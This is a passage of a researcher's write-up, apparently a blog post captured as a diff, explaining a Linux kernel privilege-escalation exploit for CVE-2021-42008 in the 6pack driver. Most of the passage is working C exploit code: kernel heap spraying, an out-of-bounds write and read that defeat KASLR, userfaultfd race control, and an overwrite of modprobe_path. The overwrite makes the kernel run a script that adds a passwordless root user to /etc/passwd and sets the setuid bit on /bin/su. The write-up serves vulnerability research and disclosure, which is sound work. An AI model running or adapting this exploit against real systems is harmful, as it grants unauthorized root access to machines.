+And again, a new call to `decode_data()` will finally set `sp->rx_count_cooked` to `0x696`. The pattern is always the same:
+
+- Write two bytes inside `sp->cooked_buf` (this time at `sp->cooked_buf[0x193]` and `sp->cooked_buf[0x194]`)
+- Update `sp->rx_count_cooked` with its previously stored value + 3 (this time 0x193 + 3: 0x196)
+- Write the third byte (this time at `sp->cooked_buf[0x195]`):
+
+![](https://syst3mfailure.io/assets/images/6.png)
+
+This will trick `decode_data()` into continuing to write the payload `0x0e bytes` inside the next object in memory. At this point we can start writing our exploit:
+
+``` c
+void prepare_exploit()
+{
+    system("echo -e '\xdd\xdd\xdd\xdd\xdd\xdd' > /tmp/asd");
+    system("chmod +x /tmp/asd");
+    system("echo '#!/bin/sh' > /tmp/x");
+    system("echo 'chmod +s /bin/su' >> /tmp/x"); // Needed for busybox, just in case
+    system("echo 'echo \"pwn::0:0:pwn:/root:/bin/sh\" >> /etc/passwd' >> /tmp/x"); // [4]
+    system("chmod +x /tmp/x");
+
+    memcpy(buff2 + 0xfc8, "/tmp/x\00", 7);
+}
+
+
+void assign_to_core(int core_id)
+{
+    cpu_set_t mask;
+    pid_t pid;
+
+    pid = getpid();
+
+    printf("[*] Assigning process %d to core %d\n", pid, core_id);
+
+    CPU_ZERO(&mask);
+    CPU_SET(core_id, &mask);
+
+    if (sched_setaffinity(getpid(), sizeof(mask), &mask) < 0) // [2]
+    {
+        perror("[X] sched_setaffinity()");
+        exit(1);
+    }
+
+    print_affinity();
+}
+
+[...]
+
+assign_to_core(0); // [1]
+prepare_exploit(); // [3]
+
+[...]
+```
+
+Since we are working in a SMD environment and with the SLUB allocator active slabs are managed per-cpu (see [kmem_cache_cpu](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/slub_def.h#L42)), we need to make sure to operate always on the same processor to maximize the success rate of our exploit. We can do this by assigning the current process to core 0 [[1]](#hl-18-37) using [sched_setaffinity()](https://linux.die.net/man/2/sched_setaffinity) [[2]](#hl-18-26) which is usable by unprivileged users.
+
+Then we call `prepare_exploit()` to prepare everything we need to exploit `modprobe` [[3]](#hl-18-38) (Check References to learn more about this technique or read my [Hotrod](https://syst3mfailure.io/hotrod) writeup).
+
+As you can see once executed by the kernel, the program will add a new user with root privileges [[4]](#hl-18-7).
+
+``` c
+void alloc_msg_queue_A(int id)
+{
+    if ((qid_A[id] = msgget(IPC_PRIVATE, 0666 | IPC_CREAT)) == -1)
+    {
+        perror("[X] msgget");
+        exit(1);
+    }
+}
+
+
+void send_msg(int qid, int size, int type, int c)
+{
+    struct msgbuf
+    {
+        long mtype;
+        char mtext[size - 0x30];
+    } msg;
+
+    msg.mtype = type;
+    memset(msg.mtext, c, sizeof(msg.mtext));
+
+    if (msgsnd(qid, &msg, sizeof(msg.mtext), 0) == -1)
+    {
+        perror("[X] msgsnd");
+        exit(1);
+    }
+}
+
+
+void *recv_msg(int qid, size_t size, int type)
+{
+    void *memdump = malloc(size);
+
+    if (msgrcv(qid, memdump, size, type, IPC_NOWAIT | MSG_COPY | MSG_NOERROR) < 0)
+    {
+        perror("[X] msgrcv");
+        return NULL;
+    }
+
+    return memdump;
+}
+
+
+void alloc_shm(int i)
+{
+    shmid[i] = shmget(IPC_PRIVATE, 0x1000, IPC_CREAT | 0600);
+
+    if (shmid[i]  < 0)
+    {
+        perror("[X] shmget fail");
+        exit(1);
+    }
+
+    shmaddr[i] = (void *)shmat(shmid[i], NULL, SHM_RDONLY);
+
+    if (shmaddr[i] < 0)
+    {
+        perror("[X] shmat");
+        exit(1);
+    }
+}
+
+[...]
+
+puts("[*] Spraying shm_file_data in kmalloc-32...");
+for (int i = 0; i < 100; i++)
+    alloc_shm(shmid[i]); // [1]
+
+puts("[*] Spraying messages in kmalloc-4k...");
+for (int i = 0; i < N_MSG; i++)
+    alloc_msg_queue_A(i); // [2]
+
+for (int i = 0; i < N_MSG; i++)
+    send_msg(qid_A[i], 0x1018, 1, 'A' + i); // [3]
+
+recv_msg(qid_A[0], 0x1018, 0); // [4]
+ptmx = init_sixpack(); // [5]
+
+[...]
+```
+
+We can continue spraying many [shm_file_data](https://elixir.bootlin.com/linux/v5.10-rc3/source/ipc/shm.c#L74) structures in **kmalloc-32**:
+
+``` c
+struct shm_file_data {
+    int id;
+    struct ipc_namespace *ns;
+    struct file *file;
+    const struct vm_operations_struct *vm_ops;
+};
+```
+
+This can be done using [shmget()](https://linux.die.net/man/2/shmget) to allocate a shared memory segment and [shmat()](https://linux.die.net/man/2/shmat) to attach it to the address space of the calling process [[1]](#hl-19-67). This, later on, will allow us to leak the [init_ipc_ns](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/ipc_namespace.h#L76) symbol, located in the kernel data section, calculate the kernel base address, and bypass `KASLR`.
+
+Afterwards, we allocate `N_MSG` (in this case `N_MSG` is equal to `6`) message queues [[2]](#hl-19-71) and then for each queue we send a message of `0x1018` bytes (0xfe8 bytes for message body, and 0x30 for message header) using `send_msg()` [[3]](#hl-19-74), a [msgsnd()](https://linux.die.net/man/2/msgsnd) wrapper. Each iteration will allocate a message in `kmalloc-4k` and a segment in `kmalloc-32`.
+
+PS: Here I only used 6 messages because the testing environment was virtually noiseless. On other systems you may want to use more message queues and spray more messages to saturate kmalloc-4k partial slabs first.
+
+Then we use `recv_msg()`, a [msgrcv()](https://linux.die.net/man/2/msgrcv) wrapper, to read a message a create a hole in the kernel heap [[4]](#hl-19-76). At this point we can finally initialize the sixpack channel as we have seen in the first section. [[5]](#hl-19-77) This will allocate a `net_device` structure in `kmalloc-4k` and a `sixpack` structure inside its private data region.
+
+All this will create the following situation in memory, where the `sixpack` structure is followed by one of the messages. This message contains a pointer to its respective segment in kmalloc-32:
+
+![](https://syst3mfailure.io/assets/images/7.png)
+
+It is important to note that we don’t know which queue the message allocated after the `sixpack` structure belongs to, so I identified the queue with `QID #X`.
+
+We are finally ready to send our malicious payload over the sixpack channel:
+
+``` c
+uint8_t *sixpack_encode(uint8_t *src)
+{
+    uint8_t *dest = (uint8_t *)calloc(1, 0x3000);
+    uint32_t raw_count = 2; // [8]
+
+    for (int count = 0; count <= PAGE_SIZE; count++)
+    {
+        if ((count % 3) == 0)
+        {
+            dest[raw_count++] = (src[count] & 0x3f);
+            dest[raw_count] = ((src[count] >> 2) & 0x30);
+        }
+        else if ((count % 3) == 1)
+        {
+            dest[raw_count++] |= (src[count] & 0x0f);
+            dest[raw_count] =    ((src[count] >> 2) & 0x3c);
+        }
+        else
+        {
+            dest[raw_count++] |= (src[count] & 0x03);
+            dest[raw_count++] = (src[count] >> 2);
+        }
+    }
+
+    return dest;
+}
+
+
+uint8_t *generate_payload(uint64_t target)
+{
+    uint8_t *encoded;
+
+    memset(buff, 0, PAGE_SIZE);
+
+    // sp->rx_count_cooked = 0x190
+    buff[0x194] = 0x90; // [2]
+
+    // sp->rx_count_cooked = 0x696
+    buff[0x19a] = 0x06; // [3]
+
+    // fix two upper bytes of msg_msg.m_list.prev
+    buff[0x19b] = 0xff; // [4]
+    buff[0x19c] = 0xff;
+
+    // msg_msg.m_ts = 0x1100
+    buff[0x1a6] = 0x11; // [5]
+
+    // msg_msg.next = target
+    if (target) // [6]
+        for (int i = 0; i < sizeof(uint64_t); i++)
+            buff[0x1ad + i] = (target >> (8 * i)) & 0xff;
+
+    encoded = sixpack_encode(buff);
+
+    // sp->status = 0x18 (to reach decode_data())
+    encoded[0] = 0x88; // [7]
+    encoded[1] = 0x98;
+
+    return encoded;
+}
+
+[...]
+
+payload = generate_payload(0); // [1]
+write(ptmx, payload, LEAK_PAYLOAD_SIZE); // [9]
+
+[...]
+```
+
+We generate and encode our malicious payload calling `generate_paylaod()` [[1]](#hl-21-64). As we have seen in the previous paragraphs, we misalign the writing frame of the `decode_data()` function by setting `sp->rx_count_cooked` to `0x190` [[2]](#hl-21-36).
+
+We overwrite the second byte of `sp->rx_count_cooked` with `0x6`, making it `0x696` [[3]](#hl-21-39). From this point on, `decode_data()` will continue writing data at `sp->cooked_buf[0x696]` and by doing so it will inevitably corrupt the two upper bytes of the `msg_msg.m_list.prev` pointer. Since we know that the two upper bytes of a heap pointer in kernel space are always `0xffff`, we can easily fix the issue [[4]](#hl-21-42).
+
+Then we set `msg_msg.m_ts` to `0x1100` [[5]](#hl-21-46), this will allow us to obtain an Out-Of-Bounds Read primitive calling `recv_msg()`. For now we don’t need to overwrite `msg_msg.next` [[6]](#hl-21-49), so we can directly encode our buffer [[7]](#hl-21-56), and set the first two bytes of the payload respectively to `0x88`, and `0x98`, to reach the vulnerable function.
+
+Since we are skipping the first two bytes, we set `sp->rx_count` to `2` in `sixpack_encode()` [[8]](#hl-21-4).
+
+Once we send our malicious payload over the sixpack channel [[9]](#hl-21-65), it will be decoded by `sixpack_decode()` resulting in the following situation in memory:
+
+![](https://syst3mfailure.io/assets/images/8.png)
+
+We have successfully overwritten `sp->rx_count_cooked` with `0x696` exploiting the buffer overflow in `sp->cooked_buf`, and tricked `decode_data()` into writing our malicious payload at `sp->cooked_buf[0x696]`.
+
+By doing so, we successfully overwritten the `m_ts` field of the message. Here is the result of our Out-Of-Bounds Write primitive showed in GDB:
+
+![](https://syst3mfailure.io/assets/images/9.png)
+
+We can proceed exploiting the Out-Of-Bounds Read:
+
+``` c
+void close_queue(int qid)
+{
+    if (msgctl(qid, IPC_RMID, NULL) < 0)
+    {
+        perror("[X] msgctl()");
+        exit(1);
+    }
+}
+
+
+int find_message_queue(uint16_t tag)
+{
+    switch (tag)
+    {
+        case 0x4141: return 0;
+        case 0x4242: return 1;
+        case 0x4343: return 2;
+        case 0x4444: return 3;
+        case 0x4545: return 4;
+        case 0x4646: return 5;
+
+        default: return -1;
+    }
+}
+
+
+void leak_pointer(void)
+{
+    uint64_t *leak;
+
+    for (int id = 0; id < N_MSG; id ++)
+    {
+        leak = (uint64_t *)recv_msg(qid_A[id], 0x1100, 0);
+
+        if (leak == NULL)
+            continue;
+
+        for (int i = 0; i < 0x220; i++)
+        {
+            if ((leak[i] & 0xffff) == INIT_IPC_NS) // [2]
+            {
+                init_ipc_ns = leak[i];
+                valid_qid = find_message_queue((uint16_t)leak[1]); // [3]
+                modprobe_path = init_ipc_ns - 0x131040; // [4]
+                return;
+            }
+        }
+    }
+}
+
+[...]
+
+leak_pointer(); // [1]
+
+[...]
+```
+
+Since we don’t now which queue the message allocated after the `sixpack` structure belongs to, we use `leak_pointer()` [[1]](#hl-22-53) to read each message, until the `init_ipc_ns` pointer is found [[2]](#hl-22-40). If we find the pointer, we obtain the correct queue id comparing the message content using `find_message_queue()` [[3]](#hl-22-43), and we finally compute the address of `modprobe_path` [[4]](#hl-22-44).
+
+If the procedure fails, it means that none of our messages has been allocated after the `sixpack` structure. In this case we can simply launch the exploit again.
+
+Here is a visual representation of what happens when we trigger the Out-Of-Bounds Read:
+
+![](https://syst3mfailure.io/assets/images/10.png)
+
+Now that we know the address of our target `modprobe_path`, we need to get an arbitrary write primitive. We could proceed initializing a new `sixpack` structure, but this would decrease the success rate of our exploit.
+
+The question is: is there a way to reuse the `sixpack` structure we just corrupted? The answer is yes! Remember when we analyzed the `tnc_init()` function? Well, when a new sixpack channel is initialized, `tnc_init()` sets a timer of `5 seconds`. When the timer fires, [resync_tnc()](https://elixir.bootlin.com/linux/v5.10-rc3/source/drivers/net/hamradio/6pack.c#L503) is called:
+
+``` c
+static void resync_tnc(struct timer_list *t)
+{
+    struct sixpack *sp = from_timer(sp, t, resync_t);
+    static char resync_cmd = 0xe8;
+
+    /* clear any data that might have been received */
+
+    sp->rx_count = 0; // [1]
+    sp->rx_count_cooked = 0; // [2]
+
+    /* reset state machine */
+
+    sp->status = 1; // [3]
+
+        [...]
+
+    /* Start resync timer again -- the TNC might be still absent */
+    mod_timer(&sp->resync_t, jiffies + SIXP_RESYNC_TIMEOUT); // [4]
+}
+```
+
+As we can see, after 5 seconds, the receiver state is reset, meaning that `sp->rx_count` and `sp->rx_count_cooked` are set to `0` [[1]](#hl-23-8) [[2]](#hl-23-9) and `sp->status` to `1` [[3]](#hl-23-13), then the 5 seconds timer is re-initialized [[4]](#hl-23-18).
+
+This means that we only need to wait 5 seconds until the receiver state is reset, then we will be able to reuse the structure to cause a second Out-Of-Bounds Write.
+
+We can proceed initializing `N_THREADS` page fault handler threads (in our case `N_THREADS` is equal to `8`):
+
+``` c
+void create_pfh_thread(int id, int ufd, void *page)
+{
+    struct pfh_args *args = (struct pfh_args *)malloc(sizeof(struct pfh_args));
+
+    args->id = id;
+    args->ufd = ufd;
+    args->page = page;
+
+    pthread_create(&pfh_tid[id], NULL, page_fault_handler, (void *)args);
+}
+
+[...]
+
+for (int i = 0; i < N_THREADS; i++) // [1]
+{
+    mmap(pages[i], PAGE_SIZE*3, PROT_READ|PROT_WRITE,
+            MAP_FIXED|MAP_ANONYMOUS|MAP_PRIVATE, -1, 0);
+    ufd[i] = initialize_ufd(pages[i]);
+}
+
+
+for (int i = 0; i < N_THREADS; i++)
+    create_pfh_thread(i, ufd[i], pages[i]); // [2]
+
+[...]
+```
+
+First, we call `mmap()` for 8 times, and each time we map 3 pages of memory. For each iteration we start monitoring the second page using `userfaultfd` [[1]](#hl-24-14). Then, we start 8 page fault handlers [[2]](#hl-24-23). Each of these threads will handle a page fault for a specific page.
+
+We can proceed allocating 8 messages in kmalloc-4k and the respective segments in kmalloc-32:
+
+``` c
+void alloc_msg_queue_B(int id)
+{
+    if ((qid_B[id] = msgget(IPC_PRIVATE, 0666 | IPC_CREAT)) == -1)
+    {
+        perror("[X] msgget");
+        exit(1);
+    }
+}
+
+
+void *allocate_msg(void *arg)
+{
+    int id = ((struct t_args *)arg)->id;
+    void *page = ((struct t_args *)arg)->page;
+
+    debug_printf("[Thread %d] Message buffer allocated at 0x%lx\n", id + 1, page + PAGE_SIZE - 0x10);
+    alloc_msg_queue_B(id);
+
+    memset(page, 0, PAGE_SIZE);
+    ((uint64_t *)(page))[0xff0 / 8] = 1; // msg_msg.m_type = 1
+
+    if (msgsnd(qid_B[id], page + PAGE_SIZE - 0x10, 0x1018, 0) < 0) // [4]
+    {
+        perror("[X] msgsnd");
+        exit(1);
+    }
+
+    debug_printf("[Thread %d] Message sent!\n", id + 1);
+}
+
+
+void create_message_thread(int id, void *page)
+{
+    struct t_args *args = (struct t_args *)malloc(sizeof(struct t_args));
+
+    args->id = id;
+    args->page = page;
+
+    pthread_create(&msg_tid[id], NULL, allocate_msg, (void *)args);
+}
+
+[...]
+
+close_queue(qid_A[valid_qid]); // [1]
+payload = generate_payload(modprobe_path - 0x8); // [2]
+
+for (int i = 0; i < N_THREADS; i++)
+    create_message_thread(i, pages[i]); // [3]
+
+waitfor(6, "Waiting for resync_tnc callback..."); // [5]
+
+[...]
+```
+
+First, we free the message allocated after the `sixpack` structure and respective segment, closing the queue [[1]](#hl-25-44). This will create a hole in the heap, allowing us to allocate another message at the same location (because of freelist LIFO behavior).
+
+We re-generate our malicious payload, this time using `modprobe_path - 0x8` as target [[2]](#hl-25-45). This will set the `msg_msg.next` pointer to `modprobe_path - 0x8`. Here we are subtracting 8 bytes from `modprobe_path` because the first QWORD of a segment must be NULL, otherwise `load_msg()` will try to access the next segment causing a crash.
+
+Afterwards, we create 8 threads using `create_message_thread()` [[3]](#hl-25-48). Each one of these threads will allocate a new message in `kmalloc-4k`. For each thread, we place the message buffer, right 0x10 bytes before the monitored page [[4]](#hl-25-22), this way the `copy_from_user()` call in `load_msg()` will cause a page fault, and we will be able suspend the copy operation.
+
+Finally we sleep for 6 seconds [[5]](#hl-25-50), allowing `resync_tnc()` to reset the `sixpack` receiver state. All this will cause the following situation in memory:
+
+![](https://syst3mfailure.io/assets/images/11.png)
+
+As we can see, one of the messages has been allocated right after the `sixpack` structure. `load_msg()` caused a page fault, and we successfully suspended the copy operation. It is important to note that even in this case we don’t know which queue the message allocated after the `sixpack` structure belongs to, so I identified the queue with `QID #Y`.
+
+We are ready to send our malicious payload over the `sixpack` channel:
+
+``` c
+[...]
+
+puts("[*] Overwriting modprobe_path...");
+write(ptmx, payload, WRITE_PAYLOAD_SIZE); // [1]
+
+[...]
+```
+
+Once we send it [[1]](#hl-26-4), it will overwrite multiple fields of the `msg_msg` structure, including the `next` pointer. Now `msg_msg->next`, points to `modprobe_path - 0x8`:
+
+![](https://syst3mfailure.io/assets/images/12.png)
+
+We can finally release all page faults:
+
+``` c
+[...]
+
+release_pfh = true;
+
+[...]
+```
+
+The `modprobe_path` string will be overwritten with the path of our malicious program `"/tmp/x"`:
+
+![](https://syst3mfailure.io/assets/images/13.png)
+
+In the final stage, we trigger the call to modprobe, and we verify if the new user with root privileges has been added:
+
+``` c
+[...]
+
+system("/tmp/asd 2>/dev/null"); // [1]
+
+if (!getpwnam("pwn")) // [2]
+{
+    puts("[X] Exploit failed, try again...");
+    goto end;
+}
+
+puts("[+] We are root!");
+system("rm /tmp/asd && rm /tmp/x");
+system("su pwn");
+
+[...]
+```
+
+First we execute a program with an unknown program header [[1]](#hl-28-3) forcing the kernel into calling [__request_module()](https://elixir.bootlin.com/linux/v5.10-rc3/source/kernel/kmod.c#L124) → [call_modprobe()](https://elixir.bootlin.com/linux/v5.10-rc3/source/kernel/kmod.c#L69) → [call_usermodehelper_exec()](https://elixir.bootlin.com/linux/v5.10-rc3/source/kernel/umh.c#L402) and executing our malicious program, then we check if the user `pwn` [[2]](#hl-28-5) has been added using [getpwnam()](https://linux.die.net/man/3/getpwnam). If the user exists, we can use `su pwn` to become root, otherwise we simply need to launch the exploit again.
+
+Here is the exploit in action:
+
+![](https://syst3mfailure.io/assets/images/exploit.gif)
+
+The complete exploit can be found here:
+
+[CVE-2021-42008: Exploiting A 16-Year-Old Vulnerability In The Linux 6pack Driver](https://github.com/0xdevil/CVE-2021-42008)
+
+The exploit is designed and tested for `Debian 11 - Kernel 5.10.0-8-amd64`. If you want to port the exploit to other kernel versions, remember that the distance between `sp->cooked_buf` and the next object in memory may change.
+
+## Conclusion
+
+In this article I showed how the techniques presented by FizzBuzz101 and me with Fire of Salvation and Wall Of Perdition can be used to exploit real vulnerabilities in the Linux Kernel.
+
+There are many other valid approaches to exploit this vulnerability. For example, after Kernel 5.11, a [first patch](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=cefdca0a86be) made `userfaultfd` completely inaccessible for unprivileged users, then a [second patch](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=d0d4730ac2e4) restricted its usage in a way that only page faults from user-mode can be handled, so in the second stage, an attacker may simply use [FUSE](https://googleprojectzero.blogspot.com/2016/06/exploiting-recursion-in-linux-kernel_20.html#:~:text=pause%20the%20kernel%20thread) to delay page faults [creating unprivileged user+mount namespaces](https://twitter.com/tehjh/status/1438330352075001856), or may [abuse discontiguous file mapping and scheduler behavior](https://static.sched.com/hosted_files/lsseu2019/04/LSSEU2019%20-%20Exploiting%20race%20conditions%20on%20Linux.pdf#page=30) instead of using userfaultfd.
+
+Another approach for the second stage may be to set `msg_msg.next` to the address of a previously leaked structure, for example [seq_operations](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/seq_file.h#L31), [subprocess_info](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/umh.h#L19), [tty_struct](https://elixir.bootlin.com/linux/v5.10-rc3/source/include/linux/tty.h#L285) and so on (check References for a list of exploitable kernel structures), and then free the message and its respective segment (now pointing to the target structure) using `msgrcv()` without the `MSG_COPY` flag.
+
+This will result in an arbitrary free primitive. From here it is possible to cause a Use-After-Free and hijack the Kernel control flow overwriting a function pointer.
+
+Another very interesting approach is the one used to exploit [CVE-2021-22555](https://google.github.io/security-research/pocs/linux/cve-2021-22555/writeup.html#achieving-a-better-use-after-free).
+
+As always, for any question or clarification, feel free to contact me (check [About](https://syst3mfailure.io/about)).
+
+## References
+
+*6pack*
+
+- <https://docs.kernel.org/networking/6pack.html>
+
+*The TTY demystified*
+
+- <https://www.linusakesson.net/programming/tty/index.php>
+
+*Jiffies in the Linux Kernel*
+
+- <https://cyberglory.wordpress.com/2011/08/21/jiffies-in-linux-kernel/>
+
+*Utilizing msg_msg Objects For Arbitrary Read And Arbitrary Write In The Linux Kernel*
+
+- <https://www.willsroot.io/2021/08/corctf-2021-fire-of-salvation-writeup.html> (Part 1: Fire Of Salvation)
+- <https://syst3mfailure.io/wall-of-perdition> (Part 2: Wall Of Perdition)
+
+*modprobe_path*
+
+- <https://lkmidas.github.io/posts/20210223-linux-kernel-pwn-modprobe/>
+
+*Exploitable kernel structures*
+
+- <https://bsauce.github.io/2021/09/26/kernel-exploit-%E6%9C%89%E7%94%A8%E7%9A%84%E7%BB%93%E6%9E%84%E4%BD%93/>
